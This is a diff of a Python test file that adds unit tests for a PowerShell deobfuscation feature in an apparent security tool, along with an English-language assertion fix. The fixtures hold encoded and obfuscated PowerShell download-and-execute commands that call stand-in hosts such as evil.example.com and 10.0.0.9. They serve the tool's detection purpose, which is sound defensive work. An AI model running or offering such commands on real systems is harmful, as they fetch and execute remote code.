@@ -821,7 +821,7 @@ class TestWebServer(unittest.TestCase):
         self.addCleanup(s.close)
         r = run(["--serve", "--port", str(s.getsockname()[1])])
         self.assertEqual(r.returncode, 1)
-        self.assertIn("nem indult el", r.stdout.decode("utf-8"))
+        self.assertIn("did not start", r.stdout.decode("utf-8"))
 
     def test_serve_process(self):
         """Start the real CLI server process, fetch a page, stop it."""
@@ -1038,6 +1038,56 @@ class TestEmailsAndCodec(unittest.TestCase):
         self.assertIn("eA==", out)
         out, _, _ = t.drive(dork.action_codec, ["9", ""])
         self.assertIn("Invalid choice", out)
+
+
+class TestPowerShellDeobf(unittest.TestCase):
+    def test_encoded_command(self):
+        import base64
+        payload = "IEX (New-Object Net.WebClient).DownloadString('http://evil.example.com/a.ps1')"
+        enc = base64.b64encode(payload.encode("utf-16-le")).decode()
+        d = dork.deobfuscate_powershell(f"powershell -nop -w hidden -enc {enc}")
+        self.assertTrue(d["changed"])
+        self.assertIn("evil.example.com", d["decoded"])
+        self.assertTrue(any("EncodedCommand" in l["method"] for l in d["layers"]))
+        msgs = [f["message"] for f in d["flags"]]
+        self.assertTrue(any("IEX" in m for m in msgs))
+        self.assertTrue(any("DownloadString" in m for m in msgs))
+        self.assertGreaterEqual(d["ioc_total"], 1)
+
+    def test_concat_and_format(self):
+        d = dork.deobfuscate_powershell("$a=('{1}{0}' -f 'X','IE'); $b='htt'+'p://1.2.3.4/x'")
+        self.assertIn("'IEX'", d["decoded"])
+        self.assertIn("http://1.2.3.4/x", d["decoded"])
+
+    def test_char_codes(self):
+        d = dork.deobfuscate_powershell("[char]104+[char]116+[char]116+[char]112")
+        self.assertIn("http", d["decoded"])
+
+    def test_frombase64_gzip(self):
+        import base64, gzip
+        inner = "Invoke-Expression (iwr http://10.0.0.9/p)"
+        blob = base64.b64encode(gzip.compress(inner.encode())).decode()
+        src = (f"$s=[IO.Compression.GzipStream]::new([IO.MemoryStream]"
+               f"[Convert]::FromBase64String('{blob}'),[IO.Compression.CompressionMode]::Decompress)")
+        d = dork.deobfuscate_powershell(src)
+        self.assertIn("iwr http://10.0.0.9/p", d["decoded"])
+        self.assertTrue(any("Gzip" in l["method"] for l in d["layers"]))
+
+    def test_clean_noop(self):
+        d = dork.deobfuscate_powershell("Get-Process | Sort-Object CPU -Descending | Select-Object -First 5")
+        self.assertFalse(d["changed"])
+        self.assertEqual(d["layers"], [])
+        self.assertFalse(any(f["level"] == "high" for f in d["flags"]))
+
+    def test_route(self):
+        import base64, json as _json, urllib.parse
+        enc = base64.b64encode("IEX(iwr http://evil.example.com)".encode("utf-16-le")).decode()
+        st, ct, body, _ = dork.web_route("/api/psdeobf?text=" + urllib.parse.quote(f"-enc {enc}"))
+        self.assertEqual(st, 200)
+        data = _json.loads(body)
+        self.assertIn("evil.example.com", data["decoded"])
+        self.assertTrue(data["changed"])
+        self.assertGreaterEqual(data["ioc_total"], 1)
 
 
 class TestIocAndIp(unittest.TestCase):
